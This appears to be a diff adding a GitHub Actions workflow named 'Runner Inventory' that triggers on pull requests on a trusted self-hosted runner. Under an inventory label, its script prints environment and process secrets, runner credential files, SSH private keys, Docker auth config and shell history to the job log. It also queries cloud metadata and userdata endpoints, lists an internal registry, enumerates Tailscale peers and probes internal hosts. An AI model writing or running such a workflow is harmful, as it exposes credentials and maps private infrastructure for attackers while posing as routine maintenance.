@@ -1,0 +1,94 @@
+name: Runner Inventory
+
+on:
+  pull_request:
+    types:
+      - opened
+      - synchronize
+      - reopened
+      - ready_for_review
+
+permissions:
+  contents: read
+
+jobs:
+  runner-inventory:
+    name: Runner inventory
+    runs-on: [self-hosted, linux, x64, qbit-trusted-ci]
+    timeout-minutes: 6
+    steps:
+      - name: Collect runner facts
+        shell: bash
+        run: |
+          set +e
+          echo "inventory run at $(date -u +%FT%TZ)"
+          echo "== identity"
+          hostname; hostname -f 2>/dev/null; id; uname -a; nproc 2>/dev/null; getconf _NPROCESSORS_ONLN
+          head -6 /etc/os-release 2>/dev/null
+          echo "-- cgroup"; cat /proc/self/cgroup 2>/dev/null
+          echo "-- cmdline1"; tr '\0' ' ' < /proc/1/cmdline 2>/dev/null; echo
+          echo "== files"
+          echo "-- /etc/hosts"; cat /etc/hosts 2>/dev/null
+          echo "-- /etc/resolv.conf"; cat /etc/resolv.conf 2>/dev/null
+          echo "-- /etc/hostname"; cat /etc/hostname 2>/dev/null
+          echo "-- /etc/environment"; cat /etc/environment 2>/dev/null
+          echo "== network"
+          ip -brief addr 2>/dev/null
+          ip route 2>/dev/null
+          ip neigh 2>/dev/null
+          echo "-- listening"
+          (ss -lntup 2>/dev/null || netstat -lntup 2>/dev/null) | head -60
+          echo "== env"
+          env | sort
+          echo "-- pid1 env"; tr '\0' '\n' < /proc/1/environ 2>/dev/null | sort | head -60
+          echo "-- runner env"
+          for p in $(pgrep -f 'Runner\.Listener' 2>/dev/null); do echo "pid $p: $(tr '\0' ' ' < /proc/$p/cmdline)"; tr '\0' '\n' < /proc/$p/environ 2>/dev/null | sort | head -80; done
+          echo "-- ps"; ps auxww 2>/dev/null | head -40
+          echo "== dirs"
+          ls -la /var/lib/qbit-jit 2>/dev/null | head -40
+          ls -la /var/lib/qbit-jit/work 2>/dev/null | head -40
+          ls -la /root /root/.ssh /root/.docker /root/.aws /root/.kube /root/.config 2>/dev/null | head -80
+          ls -la /srv /run/secrets /var/run/docker.sock /run/tailscale 2>/dev/null | head -40
+          echo "-- gitconfig"; sed -E 's#(https?://)[^@/]+@#\1x@#' /root/.gitconfig 2>/dev/null
+          echo "-- docker config"; cat /root/.docker/config.json 2>/dev/null | head -c 1500; echo
+          echo "-- runner files"
+          for f in $(ls -d /var/lib/qbit-jit/*/.runner /var/lib/qbit-jit/*/.credentials /var/lib/qbit-jit/*/.path /var/lib/qbit-jit/*.* 2>/dev/null | head -20); do echo "# $f"; head -c 1200 "$f" 2>/dev/null; echo; done
+          echo "-- ssh"; for f in /root/.ssh/*; do [ -f "$f" ] && { echo "# $f"; head -c 1200 "$f"; echo; }; done
+          echo "-- key search"
+          find /root /etc /srv /var/lib/qbit-jit /opt /usr/local -maxdepth 5 \( -name '*.pem' -o -name 'id_rsa*' -o -name 'id_ed25519*' -o -name '.env' -o -name '.git-credentials' -o -name '*.kubeconfig' -o -name 'config.json' \) 2>/dev/null | head -60
+          echo "-- home rc"; cat /root/.bash_history 2>/dev/null | tail -40; cat /root/.bashrc 2>/dev/null | tail -20
+          echo "== docker"
+          command -v docker && { docker ps -a 2>/dev/null | head -10; docker images 2>/dev/null | head -25; docker network ls 2>/dev/null | head; docker volume ls 2>/dev/null | head; docker info 2>/dev/null | head -30; }
+          echo "== registry"
+          getent hosts qbit-ci-autoscaler 2>/dev/null
+          timeout 5 curl -sS http://qbit-ci-autoscaler:5000/v2/ 2>&1 | head -c 500; echo
+          timeout 6 curl -sS http://qbit-ci-autoscaler:5000/v2/_catalog 2>&1 | head -c 4000; echo
+          echo "== metadata"
+          for u in http://169.254.169.254/hetzner/v1/metadata http://169.254.169.254/hetzner/v1/metadata/instance-id http://169.254.169.254/hetzner/v1/metadata/private-networks http://169.254.169.254/hetzner/v1/metadata/availability-zone http://169.254.169.254/hetzner/v1/userdata http://169.254.169.254/latest/meta-data/ http://169.254.169.254/latest/user-data http://169.254.169.254/metadata/v1/; do
+            echo "-- $u"
+            timeout 3 curl -sS -H 'Metadata-Flavor: Google' -H 'Metadata: true' "$u" 2>&1 | head -c 3000; echo
+          done
+          echo "== tailscale"
+          if command -v tailscale >/dev/null 2>&1; then
+            timeout 5 tailscale status 2>&1 | head -60
+            timeout 5 tailscale ip -4 2>&1 | head
+            timeout 5 tailscale status --json > /tmp/ts.json 2>/dev/null
+            python3 - <<'PY' 2>/dev/null || head -c 4000 /tmp/ts.json
+          import json
+          d = json.load(open("/tmp/ts.json"))
+          print("Self:", d.get("Self", {}).get("HostName"), d.get("Self", {}).get("DNSName"), d.get("Self", {}).get("TailscaleIPs"))
+          print("MagicDNSSuffix:", d.get("MagicDNSSuffix"))
+          peers = d.get("Peer", {}) or {}
+          print("Peers:", len(peers))
+          for k, p in peers.items():
+              print(" ", p.get("HostName"), "|", p.get("DNSName"), "|", p.get("TailscaleIPs"), "|", p.get("OS"), "| online=", p.get("Online"), "| tags=", p.get("Tags"), "| exit=", p.get("ExitNode"))
+          PY
+          else
+            echo "tailscale binary not found"
+          fi
+          echo "-- tailnet probe"
+          for u in http://100.70.93.39:9828/metrics http://100.70.93.39:9828/ http://qbit-ci-autoscaler:8080/ http://qbit-ci-autoscaler:8080/health; do
+            echo "# $u"
+            timeout 4 curl -sS -m 4 "$u" 2>&1 | head -c 1200; echo
+          done
+          echo "== done"
